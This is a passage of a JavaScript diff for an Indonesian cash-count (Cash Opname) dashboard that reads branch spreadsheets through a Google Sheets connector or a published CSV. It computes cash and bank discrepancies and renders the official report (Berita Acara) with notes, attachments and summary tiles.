+      const groups=heads.map(h=>({title:h.t,people:[]}));
+      rows[nr].forEach((v,c)=>{
+        v=String(v||'').trim(); if(!v)return;
+        let gi=-1; heads.forEach((h,k)=>{if(h.c<=c)gi=k}); if(gi<0)gi=0;
+        groups[gi]&&groups[gi].people.push({name:v,role:cell(rows,rr,c)});
+      });
+      o.sig=groups;
+    }
+  }
+  if(!o.kk)o.warn.push('Baris "Laporan Pengeluaran Kas Kecil" tidak ditemukan di sheet Berita Acara.');
+  if(!o.kb)o.warn.push('Baris "Kas Besar" tidak ditemukan di sheet Berita Acara.');
+  return o;
+}
+/* ===================== HITUNG LAPORAN ===================== */
+function fmtTransfers(list){
+  const parts=[];let prev=null;
+  list.forEach((x,i)=>{
+    const named=x.nama&&x.nama!=='-';
+    const same=x.tgl===prev;
+    const body=(named?(same?'':'a/n ')+x.nama+' ':'')+rp(x.amt);
+    parts.push(same?body:((i===0?'tgl ':'')+x.tgl+' '+body));
+    prev=x.tgl;
+  });
+  return parts.join(', ');
+}
+function explainSel(ket,no,h){
+  const ex=ket&&ket.ex&&ket.ex[String(no).toLowerCase()];
+  if(!ex||!ex.length||Math.abs(h)<0.5)return null;
+  const a=Math.abs(h),used=r2(ex.reduce((s,e)=>s+e.amt,0)),rest=r2(a-used);
+  const parts=ex.map(e=>rp(e.amt)+' karena '+e.ket);
+  if(rest>=0.5)parts.push(rp(rest)+' karena pembulatan');
+  return {list:ex,used,rest,text:'Total '+(h>0?'lebih ':'kurang ')+rp(a)+' ('+parts.join(', ')+')'};
+}
+function compute(ket,ba){
+  const R={warn:[...ba.warn],sections:[],notes:[],showSetoran:false,multi:null};
+  const sum=(arr,f)=>arr.reduce((s,x)=>s+f(x),0);
+  const kecil=r2(sum(ket.kecil,x=>x.den*x.lbr)), besar=r2(sum(ket.besar,x=>x.den*x.lbr));
+  const exp=r2(sum(ket.expenses,x=>x.amt));
+  const setorNote=ba.notes.find(n=>/setor/i.test(n.text));
+  const setAvail=r2(ket.setoran||0); /* kolom "Sudah Setor Bank" di sheet Ket */
+  let setoran=0;
+  const kasirTot=r2(sum(ket.kasir||[],x=>x.den*x.lbr));
+  const multi=ba.penAll.length>1||ba.pitAll.length>1;
+  R.kecil=kecil;R.besar=besar;R.exp=exp;R.kasir=kasirTot;R.kasirInKk=!ba.ksr&&kasirTot>0;R.hasKsr=!!ba.ksr;
+  const mk=(row,opname,extra)=>{const f=r2(row.c-row.d);return Object.assign({no:row.no,desc:row.desc,c:row.c,d:row.d,f,g:r2(opname),h:r2(opname-f)},extra||{})};
+  const tot=rows=>({tot:true,c:r2(sum(rows,x=>x.c)),d:r2(sum(rows,x=>x.d)),f:r2(sum(rows,x=>x.f)),g:r2(sum(rows,x=>x.g)),h:r2(sum(rows,x=>x.h))});
+  // seksi 1 & 2: semua baris bernomor di bagian atas Berita Acara (1, 2, 3, ... dst), per kelompok
+  const pitF=ba.pit?r2(ba.pit.c-ba.pit.d):0;
+  const pitG=Math.max(0,Math.min(besar,pitF));
+  /* Sudah Setor Bank = uang kas besar yang sudah disetor ke bank; ditambahkan ke Opname Penerimaan Kasir (Grand Total) */
+  const penF=ba.pen?r2(ba.pen.c-ba.pen.d):0;
+  const base=r2(besar-pitG);
+  if(setAvail>0&&ba.pen)setoran=setAvail; /* setoran yang diisi di sheet Ket selalu dibaca dan ditambahkan ke Penerimaan Kasir */
+  const penG=r2(base+setoran);
+  const groups=ba.top&&ba.top.length?ba.top:[[ba.kk].filter(Boolean),[ba.pen,ba.pit].filter(Boolean)].filter(g=>g.length);
+  R.oth=[];
+  groups.forEach(g=>{
+    const rows=g.map(src=>{
+      if(src===ba.kk){const r=mk(Object.assign({},src,{d:exp}),r2(kecil+(ba.ksr?0:kasirTot)),{kind:'kk'});R.kk=r;return r}
+      if(src.k==='ksr'&&src===ba.ksr){const r=mk(src,(ket.kasir&&ket.kasir.length)?kasirTot:(src.opn!=null?src.opn:r2(src.c-src.d)),{kind:'ksr'});R.oth.push(r);return r}
+      if(multi&&(src.k==='pen'||src.k==='pit')){let o=src.opn!=null?src.opn:r2(src.c-src.d);if(src.k==='pen'&&src===ba.penAll[ba.penAll.length-1])o=r2(o+setoran);const r=mk(src,o,{kind:src.k});(R.multi=R.multi||[]).push(r);return r}
+      if(src===ba.pen)return mk(src,penG,{kind:'pen'});
+      if(src===ba.pit)return mk(src,pitG,{kind:'pit'});
+      const r=mk(src,src.opn!=null?src.opn:r2(src.c-src.d),{kind:'oth'});R.oth.push(r);return r;
+    });
+    R.sections.push({rows,total:tot(rows),dec:false});
+  });
+  R.setoran=setoran;R.showSetoran=setoran>0;
+  {const pl=ket.expenses.filter(e=>norm(e.ket).replace(/\s/g,'')==='pph23').reduce((s,e)=>s+e.amt,0);R.pphLine=r2(pl)}
+  {const tg=[...new Set((ket.setoranRows||[]).map(x=>x.tgl).filter(Boolean))];if(tg.length)R.setoranTgl=tg.join(', ');else{const m=setorNote&&setorNote.text.match(/\d{1,2}\/\d{1,2}\/\d{4}/);R.setoranTgl=m?m[0]:''}}
+  // seksi 3
+  const rows3=[];
+  if(ba.kb){const r=mk(ba.kb,besar,{kind:'kb'});r.desc='Kas Besar';rows3.push(r);R.kb=r}
+  const used=new Set(),assigned=[];
+  ba.banks.forEach(b=>{b._g=b.c});
+  const unmatched=[];
+  ket.transfers.forEach(t=>{
+    const ta=acct(t.bank),tn=norm(t.bank);
+    let m=null;
+    if(ta)m=ba.banks.find(b=>acct(b.desc)===ta);
+    if(!m)m=ba.banks.find(b=>norm(b.desc)===tn);
+    if(m){m._g=r2(m._g+t.amt);(m._t=m._t||[]).push(t)} else unmatched.push(t);
+  });
+  ba.banks.forEach(b=>{const r=mk(b,b._g,{t:b._t||[],kind:'bank'});rows3.push(r)});
+  R.sections.push({rows:rows3,total:tot(rows3),dec:true,heading:'Laporan Kas Besar dan Rekening Koran Bank :'});
+  if(unmatched.length)R.warn.push('Ada '+unmatched.length+' transfer (total '+rp(sum(unmatched,x=>x.amt))+') yang rekening banknya tidak cocok dengan daftar rekening di sheet Berita Acara: '+unmatched.map(t=>t.tgl+' '+(t.nama||'')+' ['+t.bank+']').join('; ')+'. Periksa kolom Bank di sheet Ket.');
+  R.unmatched=unmatched;
+  // catatan
+  let n=0;const N=[];
+  const add=(no,text,warn)=>N.push({no:no==null?String(++n):no,text,warn});
+  if(ket.expenses.length){
+    add(R.kk?R.kk.no:null,'Total pengeluaran yang belum dicatat '+rp(exp)+' ('+ket.expenses.map(e=>e.ket+' '+rp(e.amt)).join(', ')+')');
+  }
+  if(R.kk&&Math.abs(R.kk.h)>=0.5){
+    const v=R.kk.h,xp=explainSel(ket,R.kk.no,v); add(R.kk.no,xp?xp.text:'Total '+(v>0?'lebih ':'kurang ')+rp(Math.abs(v))+' Pembulatan',xp?xp.rest>=100000||xp.rest<-0.5:false);
+  }
+  if(setoran>0){
+    const sr=(ket.setoranRows||[]).filter(x=>x.tgl||x.bank);
+    let t;
+    if(sr.length){
+      t='Sudah Setoran Tunai '+sr.map((x,i)=>(x.tgl?(i===0?'di tgl ':'tgl ')+x.tgl+' ':'')+(x.bank?'ke '+x.bank.replace(/\s*bank$/i,'')+' Bank ':'')+'senilai '+rp(x.amt)).join(', ');
+    }else{
+      t=setorNote?setorNote.text.trim():'Sudah setor tunai ke bank senilai '+rp(setoran);
+      t=/senilai Rp\s*[\d.,]+/i.test(t)?t.replace(/senilai Rp\s*[\d.,]+/i,'senilai '+rp(setoran)):t;
+    }
+    add(ba.pen?ba.pen.no:null,t);
+  }
+  (R.multi||[]).forEach(r=>{if(Math.abs(r.h)>=0.5){const v=r.h,xp=explainSel(ket,r.no,v);if(xp){add(r.no,xp.text,xp.rest>=100000||xp.rest<-0.5);return}add(r.no,Math.abs(v)<1000?('Total '+(v>0?'lebih ':'kurang ')+rp(Math.abs(v))+' Pembulatan'):('Selisih '+r.desc+' '+(v>0?'lebih ':'kurang ')+rp(Math.abs(v))),Math.abs(v)>=1000)}});
+  R.oth.forEach(r=>{const xp=Math.abs(r.h)>=0.5?explainSel(ket,r.no,r.h):null;if(xp){add(r.no,xp.text,xp.rest>=100000||xp.rest<-0.5);return}if(Math.abs(r.h)>=0.5)add(r.no,'Selisih '+r.desc+' '+(r.h>0?'lebih ':'kurang ')+rp(Math.abs(r.h)),Math.abs(r.h)>=1000)});
+  if(R.kb&&Math.abs(R.kb.h)>=0.5){
+    const v=R.kb.h,xp=explainSel(ket,R.kb.no,v); if(xp)add(R.kb.no,xp.text,xp.rest>=100000||xp.rest<-0.5); else add(R.kb.no,Math.abs(v)<1000?('Total '+(v>0?'lebih ':'kurang ')+rp(Math.abs(v))+' Pembulatan'):('Selisih kas besar '+(v>0?'lebih ':'kurang ')+rp(Math.abs(v))),Math.abs(v)>=1000);
+  }
+  rows3.forEach(r=>{
+    if(r.kind==='bank'&&(!r.t||!r.t.length)){const xp=explainSel(ket,r.no,r.h);if(xp)add(r.no,xp.text,xp.rest>=100000||xp.rest<-0.5)}
+    if(!r.t||!r.t.length)return;
+    const orig=ba.notes.find(x=>x.no.toLowerCase()===r.no.toLowerCase()&&/transfer/i.test(x.text));
+    let suffix='';
+    if(orig){const k=orig.text.lastIndexOf(')');if(k>=0)suffix=orig.text.slice(k+1).trimEnd();}
+    const tot=r2(sum(r.t,x=>x.amt));
+    add(r.no,'Total transfer belum diinput '+rp(tot)+' ('+fmtTransfers(r.t)+')'+suffix);
+  });
+  Object.keys(ket.ex||{}).forEach(no=>{const row=[...R.sections.flatMap(x=>x.rows)].find(x=>String(x.no).toLowerCase()===no);if(!row)R.warn.push('Keterangan Selisih untuk No "'+no+'" tidak cocok dengan nomor di Berita Acara.');else{const xp=explainSel(ket,no,row.h);if(!xp&&Math.abs(row.h)<0.5)R.warn.push('Keterangan Selisih No "'+no+'" diisi, tetapi tidak ada selisih pada baris itu.');else if(xp&&xp.rest<-0.5)R.warn.push('Keterangan Selisih No "'+no+'" berjumlah '+rp(xp.used)+', melebihi selisih '+rp(Math.abs(row.h))+'.')}});
+  R.notes=N;
+  return R;
+}
+/* ===================== LOAD DATA ===================== */
+const SNAP=JSON.parse($('#snapshot').textContent||'{}');
+let STATE={data:{},loadedAt:null,errors:[],usedSnap:[]},ACTIVE=null,TIMER=null,SUB='ba';
+let MCP=null,DL=null;
+async function initMcp(){
+  try{ if(window.claude&&typeof window.claude.use==='function'){ DL=await Promise.race([window.claude.use('downloads'),new Promise(r=>setTimeout(()=>r(null),8000))]); } }catch(e){DL=null}
+  try{
+    if(window.claude&&typeof window.claude.use==='function'){
+      MCP=await Promise.race([window.claude.use('mcp'),new Promise(r=>setTimeout(()=>r(null),10000))]);
+    }
+  }catch(e){MCP=null}
+}
+function mcpRows(r){
+  let p=r&&r.payload;
+  if(typeof p==='string'){try{p=JSON.parse(p)}catch(e){}}
+  if(!p&&r&&r.structuredContent)p=r.structuredContent;
+  if(!p&&r&&Array.isArray(r.content)){const tb=r.content.find(c=>c.type==='text');if(tb){try{p=JSON.parse(tb.text)}catch(e){}}}
+  if(p&&p.content&&!p.values){const tb=Array.isArray(p.content)&&p.content.find(c=>c.type==='text');if(tb){try{p=JSON.parse(tb.text)}catch(e){}}}
+  if(!p||!Array.isArray(p.values))throw Object.assign(new Error('format jawaban konektor tidak dikenali'),{code:'bad_format'});
+  return p.values;
+}
+async function readMcp(name,cols){
+  const r=await MCP.callTool(CFG.server,CFG.tool,{spreadsheetId:CFG.sheetId,range:"'"+name+"'!"+cols},{cache:false});
+  return {rows:mcpRows(r),snap:false,src:'konektor'};
+}
+function mcpMsg(e){
+  const c=e&&e.code;
+  if(c==='needs_reauth')return 'sambungan Google Sheets perlu dihubungkan ulang (claude.ai → Settings → Connectors)';
+  if(c==='server_not_connected'||c==='selection_required')return 'konektor Google Sheets belum terhubung (claude.ai → Settings → Connectors)';
+  if(c==='approval_required'||c==='not_in_manifest'||c==='consent_required')return 'izin membaca Google Sheets belum diberikan untuk halaman ini';
+  if(c==='blocked_by_policy')return 'pembacaan Google Sheets tidak diizinkan untuk akun ini';
+  if(c==='tool_error')return 'Google Sheets menolak pembacaan (cek apakah akun Anda punya akses ke spreadsheet Cash Opname)';
+  return (e&&e.message)||String(e);
+}
+async function fetchSheet(gid){
+  const url=CFG.pub+'?gid='+gid+'&single=true&output=csv&_='+Date.now();
+  const ctl=new AbortController();const to=setTimeout(()=>ctl.abort(),20000);
+  try{
+    const res=await fetch(url,{cache:'no-store',signal:ctl.signal});
+    if(!res.ok)throw new Error('HTTP '+res.status);
+    const txt=await res.text();
+    if(/^\s*<(!doctype|html)/i.test(txt))throw new Error('Bukan CSV (sheet belum dipublikasikan?)');
+    return {rows:parseCSV(txt),snap:false,src:'csv'};
+  }finally{clearTimeout(to)}
+}
+let LOADING=false;
+function pad2(n){return String(n).padStart(2,'0')}
+function compact(n){const a=Math.abs(n);let s;
+  if(a>=1e9)s=(a/1e9).toLocaleString('id-ID',{minimumFractionDigits:2,maximumFractionDigits:2})+' M';
+  else if(a>=1e6)s=(a/1e6).toLocaleString('id-ID',{maximumFractionDigits:a>=1e8?0:1})+' Jt';
+  else s=nf0.format(a);
+  return (n<0?'-':'')+'Rp '+s}
+function stampText(){
+  const d=STATE.loadedAt;if(!d)return 'Memuat data…';
+  const ds=d.toLocaleDateString('id-ID',{day:'numeric',month:'long',year:'numeric'})+', '+pad2(d.getHours())+':'+pad2(d.getMinutes());
+  if(STATE.usedSnap.length)return 'Offline · menampilkan data cadangan · dicoba '+ds;
+  return 'Live · tersinkron <b>'+ds+'</b> · otomatis tiap '+(CFG.refreshMs/60000)+' menit';
+}
+const BLN=['Januari','Februari','Maret','April','Mei','Juni','Juli','Agustus','September','Oktober','November','Desember'];
+function perFmt(s){return String(s).replace(/(\d{1,2})\/(\d{1,2})\/(\d{4})(?:\s+(\d{1,2})[.:](\d{2}))?/,(m,d,mo,y,h,mi)=>pad2(d)+'-'+(BLN[+mo-1]||mo)+'-'+y+(h!=null?' '+pad2(h)+':'+mi:''))}
+function renderChrome(){
+  const live=$('#stamp');
+  if(LOADING)live.innerHTML='Memperbarui data…';else live.innerHTML=stampText();
+  $('#lico').className='lico'+(STATE.usedSnap.length?' off':(STATE.errors.length?' warn':''));
+  $('#rlabel').textContent=LOADING?'Memuat…':'Refresh';
+  $('#bReload').disabled=LOADING;
+  document.body.classList.toggle('loading',LOADING);
+  $('#src').textContent='Sumber: Cash Opname Bengkel'+(STATE.usedSnap.length?' (data cadangan)':'');
+  const pers=[];
+  if(ACTIVE==='all'||!ACTIVE){CFG.branches.forEach(b=>{const d=STATE.data[b.key];if(d&&d.ba&&d.ba.per)pers.push(b.label+' '+perFmt(d.ba.per.replace(/^per\s*/i,'')))})}
+  else{const d=STATE.data[ACTIVE];if(d&&d.ba&&d.ba.per)pers.push(perFmt(d.ba.per.replace(/^per\s*/i,'')))}
+  const bb=CFG.branches.find(b=>b.key===ACTIVE);$('#ttl').textContent='Cash Opname '+(bb?bb.label:'Semua Bengkel');
+  $('#per').textContent=pers.length?pers.map(x=>'Per : '+x).join('\n'):'Per : -';
+}
+function renderHero(){
+  const h=$('#hero');
+  if(!STATE.loadedAt){h.innerHTML='<p class="skel">Memuat data…</p>';return}
+  const G=collectSelisih(keysFor(ACTIVE)),c=selisihCount(G);
+  const total=r2(G.reduce((s,g)=>s+g.total,0));
+  const sum=st=>r2(G.reduce((s,g)=>s+g.items.filter(i=>i.st===st).reduce((x,i)=>x+Math.abs(i.h),0),0));
+  const bad=G.filter(g=>g.items.some(i=>i.st!=='bulat'&&i.st!=='jelas')).length;
+  const nTemuan=G.reduce((s,g)=>s+g.items.length,0);
+  const tile=(cls,color,label,val,sub,k)=>'<div class="tl clk '+cls+'" data-k="'+k+'" role="button" tabindex="0" title="Klik untuk lihat detail"><div class="h"><span class="d" style="background:'+color+'"></span>'+label+'</div><div class="v">'+val+'</div><div class="s">'+sub+'</div></div>';
+  h.innerHTML='<div class="big clk" data-k="all" role="button" tabindex="0" title="Klik untuk lihat detail"><p class="lbl">Total selisih — '+(G.length>1?G.length+' bengkel':esc(G[0].b.label))+'</p><div class="num">'+(Math.abs(total)<0.5?'Rp 0':rp(total))+'</div><p class="sub">dari <b>'+nTemuan+'</b> temuan'+(G.length>1?' · <b>'+bad+'</b> cabang perlu tindak lanjut':'')+'</p></div>'+
+   '<div class="tiles4">'+
+   tile('','#d97706','Transfer belum diinput',compact(c.transferAmt),c.transfer+' rekening menunggu input','transfer')+
+   tile('','#94a3b8','Pembulatan',compact(sum('bulat')),c.bulat+' baris · selisih kecil','bulat')+
+   tile('','#d97706','Perhatian',c.perhatian+' temuan','saldo minus / bank tak cocok','perhatian')+
+   tile(c.cek?'red':'','#dc2626','Perlu dicek',c.cek?compact(sum('cek')):'-',c.cek+' temuan'+(c.cek?' · prioritas dicek':''),'cek')+
+   '</div>';
+  if(MODAL)fillModal();
+}
+async function loadAll(){
+  if(LOADING)return;
+  LOADING=true;renderChrome();
+
+  const errors=[],usedSnap=[],data={};
+  await Promise.all(CFG.branches.map(async b=>{
+    const res={};
+    for(const [k,gid,nm,cols] of [['ket',b.ketGid,b.ketName,'A1:Z700'],['ba',b.baGid,b.baName,'A1:Z200']]){
+      try{
+        if(MCP){
+          res[k]=await readMcp(nm,cols);
+        }else res[k]=await fetchSheet(gid);
+      }catch(e){
+        if(SNAP[gid]){res[k]={rows:SNAP[gid],snap:true,src:'cadangan'};usedSnap.push(b.label);}
+        else res[k]=null;
+        errors.push(b.label+' ('+(k==='ket'?'Ket':'Berita Acara')+'): '+(MCP?mcpMsg(e):(e&&e.message||e)));
+      }
+    }
+    try{
+      if(!res.ket||!res.ba)throw new Error('data tidak lengkap');
+      const ket=parseKet(res.ket.rows),ba=parseBA(res.ba.rows);
+      data[b.key]={ket,ba,rep:compute(ket,ba),snap:res.ket.snap||res.ba.snap};
+    }catch(e){data[b.key]={error:String(e&&e.message||e)}}
+  }));
+  STATE={data,loadedAt:new Date(),errors,usedSnap:[...new Set(usedSnap)]};
+  LOADING=false;
+  render();
+}
+/* ===================== RENDER ===================== */
+function alerts(){
+  const a=[];const S=STATE;
+  if(S.usedSnap.length)a.push(['err','Data langsung dari Google Sheet GAGAL dibaca untuk: '+S.usedSnap.join(', ')+'. Yang tampil adalah data cadangan (snapshot '+CFG.snapshotLabel+'), bukan data terbaru. '+(MCP?'Periksa konektor Google Sheets lalu klik Muat ulang.':'Halaman ini tidak punya konektor; pastikan spreadsheet dipublikasikan ke web (format CSV) lalu klik Muat ulang.')+' Rincian: '+S.errors.join(' | ')]);
+  else if(S.errors.length)a.push(['err','Sebagian data gagal dibaca: '+S.errors.join(' | ')]);
+  keysFor(ACTIVE).forEach(k=>{const d=S.data[k];if(d&&d.rep)d.rep.warn.forEach(w=>a.push(['inf',(ACTIVE==='all'?CFG.branches.find(b=>b.key===k).label+': ':'')+w]))});
+  $('#alerts').innerHTML=a.map(x=>'<div class="alert '+x[0]+'">'+esc(x[1])+'</div>').join('');
+}
+function totalDiff(rep){const s=rep.sections[rep.sections.length-1];return rep.sections.reduce((x,sec)=>x+Math.abs(sec.total.h),0)}
+function keysFor(a){return a==='all'||!a?CFG.branches.map(b=>b.key):[a]}
+function validKey(h){return h==='all'||CFG.branches.some(b=>b.key===h)}
+function renderTabs(){
+  const G=collectSelisih(),c=selisihCount(G),n=c.cek+c.perhatian+c.transfer;
+  const allTab='<button class="tab" role="tab" type="button" data-k="all" aria-selected="'+(ACTIVE==='all')+'"><span class="lg">Semua Bengkel</span><span class="sm">Semua</span>'+(STATE.loadedAt?'<span class="cnt'+(c.cek?' bad':'')+'" title="Temuan selisih">'+n+'</span>':'')+'</button>';
+  $('#tabs').innerHTML=allTab+CFG.branches.map(b=>{
+    const d=STATE.data[b.key];const g=G.find(x=>x.b.key===b.key);const nn=g?g.items.filter(i=>i.st!=='bulat'&&i.st!=='jelas').length:0;
+    return '<button class="tab" role="tab" type="button" data-k="'+b.key+'" aria-selected="'+(b.key===ACTIVE)+'">'+esc(b.label)+(d&&d.rep?'<span class="'+(nn?'cnt bad':'dot')+'" title="'+(nn?nn+' temuan selisih':'Tidak ada selisih')+'">'+(nn||'')+'</span>':'')+'</button>';
+  }).join('');
+  $('#tabs').querySelectorAll('.tab').forEach(t=>t.onclick=()=>{ACTIVE=t.dataset.k;render()});
+}
+function tdN(v,dec,cls){return '<td class="n'+(cls?' '+cls:'')+'">'+fmt(v,dec)+'</td>'}
+function baTable(rep,ba){
+  const set=false; /* kolom Setoran Bank disembunyikan, sama seperti file Excel contoh */
+  let h='<table class="ba"><thead><tr><th style="width:44px">No.</th><th>Description</th><th>Saldo akhir di sistem</th><th>Pengeluaran yang belum dicatat</th>'+(set?'<th>Setoran Bank</th>':'')+'<th>Saldo Buku</th><th>Opname</th><th>Selisih</th></tr></thead><tbody>';
+  const cols=set?8:7;
+  rep.sections.forEach(sec=>{
+    if(sec.heading)h+='<tr class="sec"><td colspan="'+cols+'">'+esc(sec.heading)+'</td></tr>';
+    sec.rows.forEach(r=>{
+      const dc=Math.abs(r.h)>=0.5?'diff':'';
+      h+='<tr><td class="c">'+esc(r.no)+'</td><td>'+esc(r.desc)+'</td>'+tdN(r.c,sec.dec)+tdN(r.d,sec.dec)+(set?'<td class="n">-</td>':'')+tdN(r.f,sec.dec)+tdN(r.g,sec.dec)+tdN(r.h,sec.dec,dc)+'</tr>';
+    });
+    const t=sec.total,dc=Math.abs(t.h)>=0.5?'diff':'';
+    h+='<tr class="tot"><td colspan="2" class="c">Total</td>'+tdN(t.c,sec.dec)+tdN(t.d,sec.dec)+(set?'<td class="n">-</td>':'')+tdN(t.f,sec.dec)+tdN(t.g,sec.dec)+tdN(t.h,sec.dec,dc)+'</tr>';
+    h+='<tr class="sec"><td colspan="'+cols+'" style="padding:0"></td></tr>';
+  });
+  return h+'</tbody></table>';
+}
+function sigHtml(ba){
+  if(!ba.sig.length)return '';
+  const maxp=Math.max(...ba.sig.map(g=>g.people.length),1);
+  let h='<table class="sign"><tr>'+ba.sig.map(g=>'<td class="gh" colspan="1" style="width:'+(100/ba.sig.length)+'%">'+esc(g.title)+' :</td>').join('')+'</tr><tr>';
+  h+=ba.sig.map(g=>'<td style="vertical-align:top"><table class="sign"><tr>'+g.people.map(p=>'<td style="padding-top:0"><div class="nm">'+esc(p.name)+'</div><div class="rl">'+esc(p.role)+'</div></td>').join('')+'</tr></table></td>').join('');
+  return h+'</tr></table>';
+}
+function lampiran(d,only){
+  const {ket,rep}=d;
+  const den=(arr,title,sub,set,tgl)=>'<div><p class="cap">'+title+'</p><table class="mini"><thead><tr><th>Pecahan</th><th style="text-align:right">Lembar</th><th style="text-align:right">Total</th></tr></thead><tbody>'+arr.map(x=>'<tr><td>Rp '+nf0.format(x.den)+'</td><td class="n">'+(x.lbr?nf0.format(x.lbr):'-')+'</td><td class="n">'+fmt(x.den*x.lbr)+'</td></tr>').join('')+'<tr class="tot"><td colspan="2">Total</td><td class="n">'+fmt(sub)+'</td></tr>'+(set>0?'<tr><td colspan="2">Sudah setor bank'+(tgl?' '+esc(tgl):'')+'</td><td class="n">'+fmt(set)+'</td></tr><tr class="tot"><td colspan="2">Grand Total</td><td class="n">'+fmt(r2(sub+set))+'</td></tr>':'')+'</tbody></table></div>';
+  const exp='<div><p class="cap">Pengeluaran yang belum dicatat</p><table class="mini"><thead><tr><th>Keterangan</th><th style="text-align:right">Jumlah</th></tr></thead><tbody>'+(ket.expenses.length?ket.expenses.map(e=>'<tr><td>'+esc(e.ket)+'</td><td class="n">'+fmt(e.amt)+'</td></tr>').join(''):'<tr><td colspan="2" class="mut">Tidak ada</td></tr>')+'<tr class="tot"><td>Total</td><td class="n">'+fmt(rep.exp)+'</td></tr></tbody></table></div>';
+  const ks=(ket.kasir&&ket.kasir.length)?den(ket.kasir,'Pecahan Saldo Kas Besar (Kasir)',rep.kasir):'';
+  const tr='<div style="grid-column:1/-1"><p class="cap">Transfer belum diinput</p><table class="mini"><thead><tr><th>No</th><th>Tgl</th><th>Nama</th><th style="text-align:right">Jumlah (Rp)</th><th>Keterangan</th><th>Bank</th></tr></thead><tbody>'+(ket.transfers.length?ket.transfers.map((t,i)=>'<tr><td>'+(i+1)+'</td><td>'+esc(t.tgl)+'</td><td>'+esc(t.nama)+'</td><td class="n">'+fmt(t.amt)+'</td><td>'+esc(t.ket)+'</td><td>'+esc(t.bank)+'</td></tr>').join(''):'<tr><td colspan="6" class="mut">Tidak ada</td></tr>')+'<tr class="tot"><td colspan="3">Total</td><td class="n">'+fmt(ket.transfers.reduce((s,t)=>s+t.amt,0))+'</td><td colspan="2"></td></tr></tbody></table></div>';
+  return '<section class="lamp"><h3>Lampiran: Rincian Uang dan Transfer</h3><div class="grid">'+(only==='kasir'?'':exp)+(only==='kecil'?den(ket.kecil,'Pecahan Kas Kecil',rep.kecil)+ks:only==='kasir'?ks+den(ket.besar,'Pecahan Kas Besar',rep.besar,rep.setoran,rep.setoranTgl):den(ket.kecil,'Pecahan Kas Kecil',rep.kecil)+ks+den(ket.besar,'Pecahan Kas Besar',rep.besar,rep.setoran,rep.setoranTgl)+tr)+'</div></section>';
+}
+function baHtml(d){
+  if(!d||d.error)return '<div class="paper">Data bengkel ini tidak dapat dibaca'+(d?': '+esc(d.error):'')+'.</div>';
+  const {ba,rep}=d;
+  const notes=rep.notes.map(n=>'<tr><td>'+esc(n.no)+'</td><td class="'+(n.warn?'warn':'')+'">'+esc(n.text)+'</td></tr>').join('');
+  return '<article class="paper"><h2>BERITA ACARA</h2><p class="sub">'+esc(ba.title)+'</p>'+baTable(rep,ba)+
+   '<p class="per">'+esc(ba.per)+'</p><table class="notes"><thead><tr><th>No.</th><th>Note :</th></tr></thead><tbody>'+notes+'</tbody></table>'+
+   '<p class="close">'+esc(ba.closing||'Demikian Berita Acara Cash Opname ini dibuat berdasarkan hasil pemeriksaan yang sebenarnya, untuk dipergunakan sebagaimana mestinya.')+'</p><p>'+esc(ba.medan)+'</p>'+sigHtml(ba)+lampiran(d)+'</article>';
+}
+function render(){
+  if(!ACTIVE){ACTIVE='all';try{if(location.hash)history.replaceState(null,'',location.pathname+location.search)}catch(e){}}
+  const sy=window.scrollY;
+  renderTabs();alerts();renderHero();renderChrome();
+  setTimeout(()=>window.scrollTo(0,sy),0);
+  const keys=keysFor(ACTIVE);
+  document.querySelectorAll('#seg .sg').forEach(b=>b.setAttribute('aria-selected',String(b.dataset.s===SUB)));
+  {const c=selisihCount(collectSelisih(keys)),n=c.cek+c.perhatian+c.transfer,e=$('#selCnt');e.textContent=STATE.loadedAt?n:'';e.className='cnt'+(c.cek?' bad':'')}
+  $('#view').innerHTML=SUB==='sel'?selisihHtml(keys):SUB==='st'?stView(keys):SUB==='pph'?keys.map(pphHtml).join(''):keys.map(k=>baHtml(STATE.data[k])).join('');
+  if(SUB==='st')stBind();if(SUB==='pph')pphBind();
+}
+/* ===================== LAPORAN SELISIH ===================== */
+const ST_LABEL={jelas:'Sudah dijelaskan',cek:'Perlu dicek',transfer:'Transfer belum diinput',perhatian:'Perhatian',bulat:'Pembulatan'};
+function collectSelisih(keys){
+  const groups=[];
+  CFG.branches.filter(b=>!keys||keys.includes(b.key)).forEach(b=>{
+    const d=STATE.data[b.key];
+    if(!d||!d.rep){groups.push({b,err:true,items:[],total:0});return}
+    const items=[],rep=d.rep;
+    rep.sections.forEach(sec=>sec.rows.forEach(r=>{
+      const base={label:r.no+'. '+r.desc,buku:r.f,opn:r.g,h:r.h,dec:sec.dec,kind:r.kind};
+      if(Math.abs(r.h)>=0.5){
+        if(r.kind==='bank'&&r.t&&r.t.length){
+          items.push(Object.assign(base,{st:'transfer',detail:r.t.map(t=>t.tgl+' · '+(t.nama&&t.nama!=='-'?t.nama:'(tanpa nama)')+' · '+rp(t.amt)),cek:'Transfer ini sudah masuk rekening tetapi belum diinput di sistem. Setelah diinput, saldo akhir di sistem berubah dan selisih hilang.'}));
+        }else if(explainSel(d.ket,r.no,r.h)){
+          const xp=explainSel(d.ket,r.no,r.h),ok=xp.rest<100000&&xp.rest>=-0.5;
+          items.push(Object.assign(base,{st:ok?'jelas':'cek',detail:xp.list.map(e=>rp(e.amt)+' · '+e.ket).concat(xp.rest>=0.5?[rp(xp.rest)+' · pembulatan / belum dijelaskan']:[]),cek:ok?'Selisih sudah dijelaskan di sheet "'+b.ketName+'" (Keterangan Selisih).':'Sebagian selisih ('+rp(Math.abs(xp.rest))+') belum dijelaskan di sheet "'+b.ketName+'" (Keterangan Selisih).'}));
+        }else if(Math.abs(r.h)<1000){
+          items.push(Object.assign(base,{st:'bulat',detail:[],cek:'Selisih kecil, dicatat sebagai pembulatan.'}));
+        }else{
+          let cek;
+          if(r.kind==='kk')cek='Periksa pecahan kas kecil dan daftar pengeluaran yang belum dicatat di sheet "'+b.ketName+'", serta saldo akhir di sistem di sheet "'+b.baName+'" (kolom C).';
+          else if(r.kind==='oth')cek='Selisih diambil dari kolom Opname pada baris ini di sheet "'+b.baName+'". Periksa angka Opname dan Saldo akhir di sistem pada baris tersebut.';
+          else if(r.kind==='bank')cek='Opname rekening berbeda dari saldo di sistem. Periksa saldo di sheet "'+b.baName+'" atau tambahkan transfer yang belum diinput di sheet "'+b.ketName+'".';
+          else cek='Periksa pecahan kas besar di sheet "'+b.ketName+'", kolom "Sudah Setor Bank", dan saldo akhir di sistem di sheet "'+b.baName+'".';
+          items.push(Object.assign(base,{st:'cek',detail:[],cek}));
+        }
+      }
+      if(r.kind==='bank'&&r.c<0){
+        const warn='Saldo akhir di sistem minus ('+rp(r.c)+'). Periksa apakah ada transaksi yang tercatat di rekening yang salah.';
+        const prev=items[items.length-1];
